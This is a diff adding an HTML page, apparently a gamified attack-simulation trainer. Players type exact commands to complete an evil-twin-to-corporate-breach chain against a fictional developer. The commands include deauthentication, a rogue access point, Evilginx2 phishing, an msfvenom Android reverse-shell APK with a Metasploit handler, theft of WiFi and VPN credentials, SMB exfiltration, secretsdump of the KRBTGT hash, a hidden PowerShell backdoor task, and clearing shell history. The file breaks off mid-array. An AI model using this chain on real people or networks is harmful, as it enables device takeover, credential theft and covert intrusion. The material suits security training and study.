@@ -1,0 +1,2195 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mobile Device Compromise Operations - Linux Command Training</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #E74C3C;
+            --secondary: #C0392B;
+            --terminal-bg: #0c0c0c;
+            --terminal-red: #ff4444;
+            --terminal-yellow: #ffff00;
+            --terminal-green: #00cc00;
+            --terminal-blue: #3399ff;
+            --terminal-orange: #ff8800;
+            --panel-bg: #1a1a1a;
+            --text-light: #d0d0d0;
+            --border-color: #333;
+            --hint-yellow: #ffcc00;
+            --hint-blue: #66ccff;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #2c1810 0%, #4a2c1a 100%);
+            color: var(--text-light);
+            height: 100vh;
+            overflow: hidden;
+        }
+        
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 10px;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 10px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid var(--primary);
+            flex-shrink: 0;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 8px;
+            padding: 15px;
+        }
+        
+        h1 {
+            color: var(--primary);
+            margin-bottom: 5px;
+            font-size: 2.5rem;
+            text-shadow: 0 0 10px rgba(231, 76, 60, 0.5);
+        }
+        
+        .tagline {
+            color: #ff7f7f;
+            font-size: 1.1rem;
+        }
+        
+        .scenario-info {
+            background: rgba(231, 76, 60, 0.2);
+            padding: 10px;
+            border-radius: 5px;
+            margin-top: 10px;
+            border-left: 3px solid var(--primary);
+        }
+        
+        .game-area {
+            display: flex;
+            gap: 15px;
+            flex: 1;
+            min-height: 0;
+        }
+        
+        .terminal-container {
+            flex: 2;
+            min-width: 400px;
+            background-color: var(--terminal-bg);
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 5px 15px rgba(231, 76, 60, 0.3);
+            border: 1px solid #C0392B;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .right-panel {
+            flex: 1;
+            min-width: 250px;
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+        }
+        
+        .terminal-tabs {
+            display: flex;
+            background-color: #1a1a1a;
+            border-bottom: 1px solid #333;
+        }
+        
+        .terminal-tab {
+            padding: 10px 20px;
+            background-color: #2a2a2a;
+            border: none;
+            color: #ccc;
+            cursor: pointer;
+            border-right: 1px solid #333;
+            transition: all 0.3s;
+        }
+        
+        .terminal-tab.active {
+            background-color: var(--terminal-bg);
+            color: var(--primary);
+        }
+        
+        .terminal-tab:hover {
+            background-color: #333;
+        }
+        
+        #terminal {
+            flex: 1;
+            padding: 20px;
+            overflow-y: auto;
+            background-color: var(--terminal-bg);
+            color: var(--text-light);
+            font-size: 14px;
+            line-height: 1.4;
+        }
+        
+        #commands-reference {
+            display: none;
+            flex: 1;
+            padding: 20px;
+            overflow-y: auto;
+            background-color: var(--terminal-bg);
+            color: var(--text-light);
+            font-size: 14px;
+            line-height: 1.4;
+        }
+        
+        #commands-reference.active {
+            display: block;
+        }
+        
+        .terminal-line {
+            margin-bottom: 5px;
+            display: flex;
+            align-items: flex-start;
+        }
+        
+        .terminal-prompt {
+            color: var(--primary);
+            margin-right: 5px;
+            flex-shrink: 0;
+        }
+        
+        .terminal-input {
+            background: transparent;
+            border: none;
+            color: var(--text-light);
+            font-family: inherit;
+            font-size: inherit;
+            outline: none;
+            flex: 1;
+            caret-color: var(--primary);
+        }
+        
+        .cmd-output {
+            color: #ccc;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+        }
+        
+        .cmd-output.success {
+            color: var(--terminal-green);
+        }
+        
+        .cmd-output.error {
+            color: var(--terminal-red);
+        }
+        
+        .cmd-output.info {
+            color: var(--terminal-blue);
+        }
+        
+        .cmd-output.warning {
+            color: var(--terminal-yellow);
+        }
+        
+        .stats-panel {
+            background-color: var(--panel-bg);
+            border-radius: 8px;
+            padding: 20px;
+            box-shadow: 0 5px 15px rgba(231, 76, 60, 0.3);
+            border: 1px solid #C0392B;
+        }
+        
+        .stats-title {
+            color: var(--primary);
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 1.5rem;
+            border-bottom: 1px solid #C0392B;
+            padding-bottom: 10px;
+        }
+        
+        .stat-item {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 15px;
+            padding: 10px;
+            background-color: #2a1a1a;
+            border-radius: 5px;
+        }
+        
+        .stat-label {
+            color: #ff9999;
+        }
+        
+        .stat-value {
+            color: var(--terminal-yellow);
+            font-weight: bold;
+        }
+        
+        .xp-bar {
+            width: 100%;
+            height: 20px;
+            background-color: #333;
+            border-radius: 10px;
+            overflow: hidden;
+            margin-top: 10px;
+        }
+        
+        .xp-progress {
+            height: 100%;
+            background: linear-gradient(90deg, var(--primary) 0%, #ff6666 100%);
+            width: 0%;
+            transition: width 0.5s ease;
+        }
+        
+        .objectives-panel {
+            min-width: 300px;
+            background-color: var(--panel-bg);
+            border-radius: 8px;
+            padding: 20px;
+            box-shadow: 0 5px 15px rgba(231, 76, 60, 0.3);
+            border: 1px solid #C0392B;
+            height: fit-content;
+        }
+        
+        #objectives-container {
+            height: 250px;
+            overflow-y: auto;
+        }
+        
+        .objectives-title {
+            color: var(--primary);
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 1.5rem;
+            border-bottom: 1px solid #C0392B;
+            padding-bottom: 10px;
+        }
+        
+        .objective-item {
+            background-color: #2a1a1a;
+            padding: 15px;
+            margin-bottom: 15px;
+            border-radius: 5px;
+            border-left: 4px solid #C0392B;
+            transition: all 0.3s;
+        }
+        
+        .objective-item.active {
+            border-left-color: var(--primary);
+            background-color: #3a2222;
+            box-shadow: 0 0 10px rgba(231, 76, 60, 0.2);
+        }
+        
+        .objective-item.completed {
+            border-left-color: var(--terminal-green);
+            opacity: 0.8;
+        }
+        
+        .objective-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+        }
+        
+        .objective-name {
+            font-weight: bold;
+            color: #ff9999;
+        }
+        
+        .objective-xp {
+            color: var(--terminal-yellow);
+            font-weight: bold;
+        }
+        
+        .objective-desc {
+            color: #ccc;
+            font-size: 0.9rem;
+            margin-bottom: 10px;
+        }
+        
+        .hints-container {
+            margin-top: 10px;
+            background: rgba(0, 0, 0, 0.3);
+            padding: 10px;
+            border-radius: 5px;
+        }
+        
+        .hint-item {
+            color: #ccc;
+            font-size: 0.85rem;
+            margin-bottom: 8px;
+            padding-left: 15px;
+            position: relative;
+            display: none;
+        }
+        
+        .hint-item.visible {
+            display: block;
+        }
+        
+        .hint-item:before {
+            content: "💡";
+            position: absolute;
+            left: 0;
+        }
+        
+        .hint-item.used {
+            color: var(--hint-yellow);
+        }
+        
+        .hint-item.answer {
+            color: var(--hint-blue);
+            font-weight: bold;
+        }
+        
+        .hint-button {
+            background-color: var(--primary);
+            color: white;
+            border: none;
+            padding: 8px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 0.8rem;
+            margin-top: 10px;
+            transition: background-color 0.3s;
+        }
+        
+        .hint-button:hover:not(:disabled) {
+            background-color: var(--secondary);
+        }
+        
+        .hint-button:disabled {
+            background-color: #666;
+            cursor: not-allowed;
+        }
+        
+        .achievement-toast {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+            transform: translateX(400px);
+            transition: transform 0.5s ease;
+            z-index: 1000;
+            min-width: 300px;
+        }
+        
+        .achievement-toast.show {
+            transform: translateX(0);
+        }
+        
+        .achievement-toast.level-up {
+            background: linear-gradient(135deg, #f39c12, #e67e22);
+        }
+        
+        .toast-title {
+            font-weight: bold;
+            margin-bottom: 5px;
+            font-size: 1.1rem;
+        }
+        
+        .toast-desc {
+            font-size: 0.9rem;
+            opacity: 0.9;
+        }
+        
+        .command-category {
+            color: var(--primary);
+            font-weight: bold;
+            margin: 20px 0 10px 0;
+            padding-bottom: 5px;
+            border-bottom: 1px solid #333;
+        }
+        
+        .command-item {
+            margin-bottom: 15px;
+            padding: 10px;
+            background-color: #1a1a1a;
+            border-radius: 5px;
+            border-left: 3px solid var(--primary);
+        }
+        
+        .command-name {
+            color: var(--terminal-yellow);
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .command-desc {
+            color: #ccc;
+            font-size: 0.9rem;
+        }
+        
+        @media (max-width: 768px) {
+            .game-area {
+                flex-direction: column;
+            }
+            
+            .right-panel {
+                min-width: unset;
+            }
+            
+            .terminal-container {
+                min-width: unset;
+                height: 400px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <h1><i class="fas fa-mobile-alt"></i> Mobile Device Compromise Operations</h1>
+            <p class="tagline">Advanced Mobile Attack Chain Simulation - Coffee Shop Evil Twin</p>
+            <div class="scenario-info">
+                <strong>SCENARIO:</strong> Corporate breach via employee mobile device compromise through coffee shop evil twin attack → Android exploitation → corporate network infiltration
+                <br><strong>TARGET:</strong> TechCorp Senior Developer (John Mitchell) → Corporate Network (10.0.0.0/8)
+                <br><strong>CLASSIFICATION:</strong> CONFIDENTIAL - Mobile Attack Chain Training
+            </div>
+        </header>
+        
+        <div class="game-area">
+            <div class="terminal-container">
+                <div class="terminal-tabs">
+                    <button class="terminal-tab active" onclick="switchTab('terminal')">
+                        <i class="fas fa-terminal"></i> Terminal
+                    </button>
+                    <button class="terminal-tab" onclick="switchTab('commands')">
+                        <i class="fas fa-list"></i> Commands
+                    </button>
+                </div>
+                
+                <div id="terminal">
+                    <!-- Terminal content will be populated by JavaScript -->
+                </div>
+                
+                <div id="commands-reference">
+                    <!-- Commands reference will be populated by JavaScript -->
+                </div>
+            </div>
+            
+            <div class="right-panel">
+                <div class="objectives-panel">
+                    <div class="objectives-title"><i class="fas fa-bullseye"></i> Attack Phases</div>
+                    <div id="objectives-container">
+                        <!-- Objectives will be populated by JavaScript -->
+                    </div>
+                </div>
+                
+                <div class="stats-panel">
+                    <div class="stats-title"><i class="fas fa-chart-line"></i> Attack Progress</div>
+                    <div class="stat-item">
+                        <span class="stat-label">Threat Level:</span>
+                        <span class="stat-value" id="level">1</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Attack Score:</span>
+                        <span class="stat-value" id="xp">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Devices Compromised:</span>
+                        <span class="stat-value" id="tools-used">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Data Exfiltrated:</span>
+                        <span class="stat-value" id="malware-analyzed">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Success Rate:</span>
+                        <span class="stat-value" id="success-rate">100%</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Current Role:</span>
+                        <span class="stat-value" id="current-role">Script Kiddie</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Next Level:</span>
+                        <span class="stat-value" id="next-level-xp">100</span>
+                    </div>
+                    <div class="xp-bar">
+                        <div class="xp-progress" id="xp-progress"></div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <div class="achievement-toast" id="achievement-toast">
+        <div class="toast-title" id="toast-title"></div>
+        <div class="toast-desc" id="toast-desc"></div>
+    </div>
+
+    <script>
+        // Game state and variables
+        let gameState = {
+            level: 1,
+            xp: 0,
+            xpToNextLevel: 100,
+            toolsUsed: 0,
+            malwareAnalyzed: 0,
+            totalAttempts: 0,
+            correctAttempts: 0,
+            currentRole: "Script Kiddie",
+            hintsUsed: 0,
+            roles: [
+                { name: "Script Kiddie", xpRequired: 0 },
+                { name: "WiFi Hacker", xpRequired: 200 },
+                { name: "Mobile Exploiter", xpRequired: 500 },
+                { name: "Social Engineer", xpRequired: 800 },
+                { name: "Network Infiltrator", xpRequired: 1200 },
+                { name: "Advanced Persistent Threat", xpRequired: 1800 },
+                { name: "Elite Mobile Hacker", xpRequired: 2500 }
+            ]
+        };
+
+        let terminal, input, inputLine;
+        let achievementToast, toastTitle, toastDesc;
+        let currentObjectiveIndex = 0;
+
+        // Mobile attack chain objectives - Coffee Shop Evil Twin to Corporate Breach
+        const objectives = [
+            // Phase 1-3: OSINT & Target Reconnaissance
+            {
+                id: 1,
+                name: "OSINT Target Research",
+                description: "Use theHarvester tool to enumerate TechCorp domain for employee emails and social media profiles. Focus on finding John Mitchell's contact information and online presence.",
+                requiredCommand: "theharvester -d techcorp.com -l 500 -b google,linkedin,twitter",
+                xpReward: 50,
+                active: true,
+                completed: false,
+                hints: [
+                    "Use theHarvester with -d flag for domain name",
+                    "Set limit to 500 results with -l flag",
+                    "Search google, linkedin, and twitter data sources with -b flag"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 2,
+                name: "Social Media Reconnaissance",
+                description: "Run Sherlock username enumeration tool to find john_mitchell_dev's social media accounts. Look for location patterns and daily routine information across platforms.",
+                requiredCommand: "sherlock john_mitchell_dev --timeout 10 --print-found",
+                xpReward: 75,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use sherlock command with the username found from previous research",
+                    "Set timeout to 10 seconds with --timeout flag",
+                    "Show only found accounts with --print-found flag"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 3,
+                name: "WiFi Network Reconnaissance",
+                description: "Use airodump-ng to scan for WiFi networks at Brew & Bytes Coffee. Put wireless interface in monitor mode first, then capture all available networks and connected devices.",
+                requiredCommand: "airodump-ng wlan0mon --band abg --write coffee_survey",
+                xpReward: 100,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use airodump-ng with wlan0mon interface (monitor mode)",
+                    "Scan all bands (a, b, g) with --band abg flag",
+                    "Save results to file with --write coffee_survey"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 4-6: Evil Twin Setup & Deployment
+            {
+                id: 4,
+                name: "Monitor Mode Setup",
+                description: "Enable monitor mode on wireless interface using airmon-ng. This allows packet injection and monitoring required for evil twin attack. Kill interfering processes if needed.",
+                requiredCommand: "airmon-ng start wlan0",
+                xpReward: 75,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use airmon-ng command with start action",
+                    "Target wlan0 interface for monitor mode",
+                    "This creates wlan0mon interface automatically"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 5,
+                name: "Evil Twin AP Creation",
+                description: "Create rogue access point using hostapd with identical SSID 'BrewBytes_Guest'. Configure /etc/hostapd/evil_twin.conf with same channel (6) as legitimate AP but stronger signal.",
+                requiredCommand: "hostapd /etc/hostapd/evil_twin.conf",
+                xpReward: 150,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use hostapd command with configuration file path",
+                    "Config file location: /etc/hostapd/evil_twin.conf",
+                    "File should contain SSID=BrewBytes_Guest and channel=6"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 6,
+                name: "Captive Portal Setup",
+                description: "Deploy Evilginx2 phishing framework to create captive portal at 192.168.4.1. Clone legitimate coffee shop login page and enable credential harvesting with session hijacking.",
+                requiredCommand: "python3 /opt/evilginx2/evilginx -p /opt/evilginx2/phishlets",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Run python3 with evilginx script at /opt/evilginx2/evilginx",
+                    "Use -p flag to specify phishlets directory",
+                    "Phishlets directory path: /opt/evilginx2/phishlets"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 7-9: Target Engagement & Device Compromise
+            {
+                id: 7,
+                name: "Deauthentication Attack",
+                description: "Use aireplay-ng to send deauth frames targeting John's device (A4:B5:C6:D7:E8:F9) connected to legitimate AP (00:1A:2B:3C:4D:5E). Send 10 deauth packets to force reconnection.",
+                requiredCommand: "aireplay-ng --deauth 10 -a 00:1A:2B:3C:4D:5E -c A4:B5:C6:D7:E8:F9 wlan0mon",
+                xpReward: 125,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use aireplay-ng with --deauth 10 for 10 packets",
+                    "Target AP BSSID with -a 00:1A:2B:3C:4D:5E",
+                    "Target client MAC with -c A4:B5:C6:D7:E8:F9 on wlan0mon"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 8,
+                name: "Evil Twin Connection",
+                description: "Monitor network traffic using tcpdump on wlan0mon interface. Capture packets to file evil_twin_capture.pcap to record John's device connecting to rogue AP.",
+                requiredCommand: "tcpdump -i wlan0mon -w evil_twin_capture.pcap",
+                xpReward: 100,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use tcpdump with -i flag for interface wlan0mon",
+                    "Write to file with -w flag",
+                    "Output filename: evil_twin_capture.pcap"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 9,
+                name: "Android Exploitation Prep",
+                description: "Generate Android reverse TCP meterpreter payload using msfvenom. Target Samsung Galaxy S23 (Android 14, API 34) with LHOST=192.168.4.1 (evil twin gateway) and LPORT=4444.",
+                requiredCommand: "msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.4.1 LPORT=4444 -o malicious_update.apk",
+                xpReward: 175,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use msfvenom with -p android/meterpreter/reverse_tcp payload",
+                    "Set LHOST=192.168.4.1 and LPORT=4444",
+                    "Output to file with -o malicious_update.apk"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 10-12: Mobile Device Exploitation
+            {
+                id: 10,
+                name: "Metasploit Handler Setup",
+                description: "Start msfconsole and configure multi/handler exploit with android/meterpreter/reverse_tcp payload. Set LHOST=192.168.4.1, LPORT=4444 to match APK payload and start listener.",
+                requiredCommand: "msfconsole -x 'use exploit/multi/handler; set payload android/meterpreter/reverse_tcp; set LHOST 192.168.4.1; set LPORT 4444; exploit'",
+                xpReward: 150,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use msfconsole -x to execute commands automatically",
+                    "Commands: use exploit/multi/handler; set payload android/meterpreter/reverse_tcp",
+                    "Set LHOST 192.168.4.1; set LPORT 4444; exploit"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 11,
+                name: "Social Engineering Delivery",
+                description: "Launch Social Engineer Toolkit (SET) to deliver malicious APK via captive portal. Configure fake 'Security Update Required' notification with urgency and authority messaging.",
+                requiredCommand: "python3 /opt/social-engineer-toolkit/setoolkit",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Run python3 with SET script path",
+                    "Script location: /opt/social-engineer-toolkit/setoolkit",
+                    "Select Social-Engineering Attacks > Website Attack Vectors"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 12,
+                name: "Android Shell Access",
+                description: "Interact with established meterpreter session #1 on John's Samsung Galaxy S23. Verify device access and meterpreter capabilities for Android post-exploitation.",
+                requiredCommand: "sessions -i 1",
+                xpReward: 250,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use sessions command with -i flag",
+                    "Session number is 1",
+                    "Command format: sessions -i 1"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 13-15: Mobile Device Intelligence Gathering
+            {
+                id: 13,
+                name: "Device Information Gathering",
+                description: "Run sysinfo command in meterpreter session to extract complete device details: Samsung SM-G998B model, Android 14 OS, IMEI 351756061523456, and system architecture.",
+                requiredCommand: "sysinfo",
+                xpReward: 100,
+                active: false,
+                completed: false,
+                hints: [
+                    "Type sysinfo command in meterpreter prompt",
+                    "No parameters needed - just sysinfo",
+                    "Command shows device model, OS, and IMEI"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 14,
+                name: "Corporate App Discovery",
+                description: "Execute Android post-exploitation module to enumerate all installed applications. Focus on finding TechCorp VPN (com.techcorp.vpn) and corporate communication apps like Slack.",
+                requiredCommand: "run post/android/gather/enum_applications",
+                xpReward: 150,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use meterpreter post-exploitation modules (built into Metasploit)",
+                    "Module path: post/android/gather/enum_applications",
+                    "Look for corporate apps with company-specific package names"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 15,
+                name: "Credential Harvesting",
+                description: "Run WiFi profile enumeration module to extract saved network credentials including TechCorp_Corporate network with WPA3 password: Tc0rp2024!Secure.",
+                requiredCommand: "run post/android/gather/enum_wifi_profiles",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use meterpreter post module: post/android/gather/enum_wifi_profiles",
+                    "Module extracts saved WiFi SSIDs and passwords",
+                    "Corporate networks often have predictable naming patterns"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 16-18: Corporate Network Infiltration
+            {
+                id: 16,
+                name: "VPN Configuration Theft",
+                description: "Download TechCorp VPN configuration file from Android app data directory /data/data/com.techcorp.vpn/files/config.ovpn to local /tmp/ directory for analysis.",
+                requiredCommand: "download /data/data/com.techcorp.vpn/files/config.ovpn /tmp/techcorp_vpn.ovpn",
+                xpReward: 250,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use meterpreter download command: download <remote_path> <local_path>",
+                    "VPN configs stored in app-specific data directories",
+                    "OpenVPN files typically have .ovpn extension"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 17,
+                name: "Corporate VPN Connection",
+                description: "Connect to TechCorp internal network using stolen OpenVPN config file and John's Active Directory credentials (jmitchell:DevSecOps2024!) via auth-user-pass file.",
+                requiredCommand: "openvpn --config /tmp/techcorp_vpn.ovpn --auth-user-pass /tmp/john_creds.txt",
+                xpReward: 300,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use extracted VPN configuration for corporate network access",
+                    "Create credential file with username and password on separate lines",
+                    "Establish VPN tunnel to gain internal network connectivity"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 18,
+                name: "Internal Network Discovery",
+                description: "Perform comprehensive nmap scan of TechCorp internal network 10.0.0.0/16 subnet using SYN scan (-sS), version detection (-sV), and OS detection (-O) on top 1000 ports.",
+                requiredCommand: "nmap -sS -sV -O 10.0.0.0/16 --top-ports 1000",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Perform comprehensive network scan to identify internal systems",
+                    "Use stealth scanning techniques to avoid detection",
+                    "Focus on high-value targets like domain controllers and file servers"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 19-21: Lateral Movement & Privilege Escalation
+            {
+                id: 19,
+                name: "Domain Controller Discovery",
+                description: "Use nslookup to query DNS for LDAP service records to identify TechCorp domain controller DC01.techcorp.local at IP 10.0.1.10 running Windows Server 2022.",
+                requiredCommand: "nslookup _ldap._tcp.dc._msdcs.techcorp.local",
+                xpReward: 150,
+                active: false,
+                completed: false,
+                hints: [
+                    "nslookup is built into most Linux distributions",
+                    "Query _ldap._tcp.dc._msdcs.<domain> for domain controller SRV records",
+                    "LDAP service typically runs on port 389/636 on domain controllers"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 20,
+                name: "SMB Enumeration",
+                description: "Use smbclient to list available SMB shares on file server FS01.techcorp.local (10.0.2.50) using John's stolen Active Directory credentials for authentication.",
+                requiredCommand: "smbclient -L //10.0.2.50 -U jmitchell%DevSecOps2024!",
+                xpReward: 175,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use smbclient to enumerate available file shares",
+                    "Authenticate with stolen credentials for share access",
+                    "Identify accessible file shares for data exfiltration"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 21,
+                name: "BloodHound Data Collection",
+                description: "Execute BloodHound.py Python script to collect Active Directory data for attack path analysis. Use John's credentials to enumerate domain users, groups, and privilege relationships.",
+                requiredCommand: "python3 /opt/BloodHound.py/bloodhound.py -u jmitchell -p 'DevSecOps2024!' -d techcorp.local -ns 10.0.1.10 -c all",
+                xpReward: 250,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use BloodHound for comprehensive Active Directory enumeration",
+                    "Collect all available data types for attack path analysis",
+                    "Map privilege escalation routes and admin relationships"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 22-24: Data Exfiltration & Persistence
+            {
+                id: 22,
+                name: "Sensitive Data Discovery",
+                description: "Connect to Development SMB share on file server and recursively list contents to locate source code repositories containing API keys and database credentials.",
+                requiredCommand: "smbclient //10.0.2.50/Development -U jmitchell%DevSecOps2024! -c 'recurse ON; ls'",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use smbclient with -c flag to execute commands automatically",
+                    "Command 'recurse ON; ls' enables recursive directory listing",
+                    "Look for config files, .env files, and source code directories"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 23,
+                name: "Source Code Exfiltration",
+                description: "Use smbget tool to recursively download TechCorp mobile application source code directory containing hardcoded AWS credentials and API keys from Development share.",
+                requiredCommand: "smbget -R smb://10.0.2.50/Development/MobileApp/ -U jmitchell%DevSecOps2024!",
+                xpReward: 300,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use smbget for recursive file downloads from SMB shares",
+                    "Target source code directories for intellectual property theft",
+                    "Look for configuration files with hardcoded credentials and API keys"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 24,
+                name: "Persistence Establishment",
+                description: "Create scheduled task on John's workstation WS-JMITCHELL (10.0.3.25) using schtasks command. Configure hidden PowerShell backdoor to run daily at 9:00 AM for persistent access.",
+                requiredCommand: "schtasks /create /tn 'SystemUpdate' /tr 'powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\\temp\\backdoor.ps1' /sc daily /st 09:00 /s 10.0.3.25 /u jmitchell /p DevSecOps2024!",
+                xpReward: 250,
+                active: false,
+                completed: false,
+                hints: [
+                    "schtasks is Windows built-in command, accessible via SMB/WinRM",
+                    "Use /create to create task, /tn for task name, /tr for command to run",
+                    "Flags: /sc for schedule, /st for start time, /s for remote system"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            
+            // Phase 25-26: Advanced Persistence & Cleanup
+            {
+                id: 25,
+                name: "Golden Ticket Creation",
+                description: "Use Impacket secretsdump.py script to extract KRBTGT hash from domain controller for golden ticket creation. This provides persistent domain admin access.",
+                requiredCommand: "python3 /opt/impacket/examples/secretsdump.py techcorp.local/jmitchell:DevSecOps2024!@10.0.1.10",
+                xpReward: 400,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use Impacket secretsdump for domain hash extraction",
+                    "Target the domain controller for KRBTGT hash retrieval",
+                    "KRBTGT hash enables golden ticket attacks for persistent domain access"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 26,
+                name: "Attack Chain Cleanup",
+                description: "Clean up attack traces by stopping monitor mode interfaces, removing temporary evil twin files, and clearing bash command history to avoid detection.",
+                requiredCommand: "airmon-ng stop wlan0mon && rm -rf /tmp/evil_twin* && history -c",
+                xpReward: 200,
+                active: false,
+                completed: false,
+                hints: [
+                    "Use && to chain multiple cleanup commands together",
+                    "airmon-ng stop disables monitor mode, rm -rf removes files recursively",
+                    "history -c clears current session command history"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            }
+        ];
+
+        // Mobile attack commands reference
+        const mobileCommands = [
+            // OSINT & Reconnaissance
+            { command: "theharvester -d techcorp.com -l 500 -b google,linkedin,twitter", description: "OSINT email and employee enumeration", category: "osint" },
+            { command: "sherlock john_mitchell --timeout 10 --print-found", description: "Social media username enumeration", category: "osint" },
+            { command: "recon-ng", description: "Comprehensive OSINT framework", category: "osint" },
+            { command: "maltego", description: "Visual link analysis and data mining", category: "osint" },
+            
+            // WiFi Reconnaissance & Evil Twin
+            { command: "airodump-ng wlan0mon --band abg --write coffee_survey", description: "WiFi network discovery and monitoring", category: "wifi" },
+            { command: "airmon-ng start wlan0", description: "Enable monitor mode on wireless interface", category: "wifi" },
+            { command: "hostapd /etc/hostapd/evil_twin.conf", description: "Create rogue access point", category: "wifi" },
+            { command: "aireplay-ng --deauth 10 -a 00:1A:2B:3C:4D:5E -c A4:B5:C6:D7:E8:F9 wlan0mon", description: "Targeted deauthentication attack", category: "wifi" },
+            { command: "tcpdump -i wlan0mon -w evil_twin_capture.pcap", description: "Capture network traffic", category: "wifi" },
+            
+            // Mobile Exploitation
+            { command: "msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.4.1 LPORT=4444 -o malicious_update.apk", description: "Generate Android payload", category: "mobile" },
+            { command: "msfconsole -x 'use exploit/multi/handler; set payload android/meterpreter/reverse_tcp; set LHOST 192.168.4.1; set LPORT 4444; exploit'", description: "Setup Metasploit handler", category: "mobile" },
+            { command: "python3 /opt/social-engineer-toolkit/setoolkit", description: "Social engineering attack framework", category: "mobile" },
+            { command: "sessions -i 1", description: "Interact with meterpreter session", category: "mobile" },
+            { command: "sysinfo", description: "Get device system information", category: "mobile" },
+            { command: "run post/android/gather/enum_applications", description: "Enumerate installed Android apps", category: "mobile" },
+            { command: "run post/android/gather/enum_wifi_profiles", description: "Extract saved WiFi credentials", category: "mobile" },
